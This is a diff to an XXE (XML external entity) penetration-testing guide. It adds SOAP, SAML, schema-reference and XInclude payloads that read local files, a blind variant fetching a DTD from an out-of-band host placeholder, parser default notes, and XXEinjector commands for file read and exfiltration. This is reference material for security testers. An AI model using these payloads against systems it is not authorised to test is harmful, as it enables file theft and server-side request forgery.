@@ -176,38 +176,61 @@ A PDF with an embedded XFA (XML Forms Architecture) form carries XML that a back
 
 ### SOAP
 
+A DOCTYPE is only valid in the prolog, before the root element; one placed inside `<soap:Body>` is malformed and the parser stops before resolving anything. SOAP 1.1/1.2 also forbid DTDs in messages, so compliant stacks reject the prolog form too; it works only where the envelope reaches a DTD-enabled parser anyway.
+
 ```xml
+<!-- (a) prolog DOCTYPE before the Envelope -->
+<?xml version="1.0"?>
+<!DOCTYPE soap:Envelope [ <!ENTITY xxe SYSTEM "file:///etc/hostname"> ]>
 <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
-  <soap:Body>
-    <!DOCTYPE r [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
-    <r>&xxe;</r>
-  </soap:Body>
+  <soap:Body><getUser><id>&xxe;</id></getUser></soap:Body>
 </soap:Envelope>
+
+<!-- (b) blind variant: external DTD, then the error-based pattern from section 4 -->
+<?xml version="1.0"?>
+<!DOCTYPE soap:Envelope [ <!ENTITY % ext SYSTEM "http://<id>.oast.site/x.dtd"> %ext; ]>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><ping/></soap:Body></soap:Envelope>
+
+<!-- (c) XML carried as a string parameter and parsed again by the service: inner prolog DOCTYPE -->
+<soap:Body><importXml><data><![CDATA[<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><r>&xxe;</r>]]></data></importXml></soap:Body>
+
+<!-- (d) DTD refused: XInclude in a Body element (only if the stack processes XInclude) -->
+<id xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hostname"/></id>
 ```
+
+Worked example (XBOW, 2025-06-30, Akamai CloudTest CVE-2025-49493): in-band probing gave only a parser error, CDATA and nested internal parameter-entity attempts failed, an interactsh hit showed the external DTD was fetched, and the error-based external-DTD pattern leaked the file in a "file not found" message across most `/concerto/services/*` SOAP endpoints. Vendor fix: DTD processing disabled.
 
 ### SAML (SSO)
 
 ```text
 # 1. capture the ACS POST, grab SAMLResponse (base64, sometimes DEFLATE-compressed for Redirect binding)
 # 2. base64 -d (and inflate for redirect binding) -> raw assertion XML
-# 3. inject DOCTYPE + entity at the top of the assertion
+# 3. inject the DOCTYPE + entity in the prolog, before the root <samlp:Response> element (not inside the assertion)
 # 4. re-compress (if redirect) + re-base64 + URL-encode; replay
 #    Burp SAML Raider / samltool automate the decode/edit/encode loop
 ```
 
 ### RSS / Atom / UBL e-invoice / config import
 
-Any importer that accepts a feed, invoice (UBL/PEPPOL/Factur-X), or config as XML is a sink — inject the DOCTYPE at the document top identically to the SOAP example.
+Any importer that accepts a feed, invoice (UBL/PEPPOL/Factur-X), or config as XML is a sink — put the DOCTYPE in the prolog, before the root element, as in SOAP form (a).
+
+### Schema references (DOCTYPE blocked, validation on)
+
+```xml
+<r xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:noNamespaceSchemaLocation="http://<id>.oast.site/s.xsd">x</r>
+```
+A hit means the validator fetches external schemas; GeoTools `gt-xsd-core` (CVE-2025-30220) did so without the configured `EntityResolver`, turning it into XXE + SSRF.
 
 ## 9. Per-parser cheat notes
 
 | Parser / stack | Default state | Notes |
 |---|---|---|
-| libxml2 (PHP/Nokogiri/lxml) | external entities **off** since 2.9.0, but `LIBXML_NOENT`/`LIBXML_DTDLOAD` re-enable | `php://filter` wrappers; `XML_PARSE_NONET` only blocks `http:` (use `ftp:`/local DTD) — PT Swarm |
+| libxml2 (PHP/Nokogiri/lxml) | external entities **off** since 2.9.0, but `LIBXML_NOENT`/`LIBXML_DTDLOAD` re-enable | `php://filter` wrappers; `XML_PARSE_NONET` only blocks `http:` (use `ftp:`/local DTD) — PT Swarm. 2.13+ adds `XML_PARSE_NO_XXE` (PHP 8.4 `LIBXML_NO_XXE`), and builds may lack the built-in HTTP client, so a missing HTTP callback is weak evidence — fall back to error-based / local DTD |
 | Xerces / Java (SAX/DOM/StAX) | often on in legacy config | `jar:`, `netdoc:`, `ftp:` schemes; param-entity OOB; JDK blocks remote-codebase by default |
 | MSXML / .NET `XmlDocument` | `DtdProcessing` varies by version; old = on | `XmlResolver` must be nulled; SharePoint URL-parse-confusion (CVE-2024-30043) |
-| Expat (Python stdlib) | external entities **off** by default | still vulnerable to billion-laughs; prefer `defusedxml` |
-| Expat via `xml.sax`/`lxml` w/ resolver | depends | lxml resolves network entities only with `no_network=False` |
+| Expat (Python stdlib) | no external entity or DTD fetching by default | entity-expansion DoS depends on the bundled Expat version; check `pyexpat.EXPAT_VERSION`; `defusedxml` optional |
+| lxml (Python, libxml2) | `XMLParser()`: `resolve_entities='internal'` since 5.0, `no_network=True` | `iterparse()` and `ETCompatXMLParser()` still resolved external entities by default until **6.1.0** (CVE-2026-41066) — test Python XML import/stream endpoints for local file read |
+| Java JAXP (JDK 22+) | `jdk.xml.dtd.support` defaults to `allow`; `javax.xml.accessExternal*` default `all` | a modern JDK alone is no sign of safety |
 
 ## 10. DoS (billion laughs / quadratic blowup) — GATED, lab-only
 
@@ -228,7 +251,10 @@ Never fire at production. Report as a finding; prove only in an owned lab with a
 
 ```bash
 # XXEinjector — automates file read / OOB / brute-force over a captured request
-ruby XXEinjector.rb --host=<oast-ip> --httpport=8000 --file=req.txt --path=/etc --oob=http
+# Ruby XXEinjector.rb or the equivalent Python 3 XXEinjector.py (same options); FTP is the default OOB channel
+ruby XXEinjector.rb --host=<your-ip> --httpport=8000 --file=req.txt --path=/etc --oob=http
+ruby XXEinjector.rb --file=req.txt --brute=paths.txt --localdtd --phpfilter     # error-based local DTD, no egress
+ruby XXEinjector.rb --host=<your-ip> --file=req.txt --path=/etc --2ndfile=req2.txt  # second-order
 # oxml_xxe / docem — inject into OOXML/SVG/PDF office formats
 # Burp: SAML Raider (SAML), Collaborator (OOB), active scan XXE checks
 ```
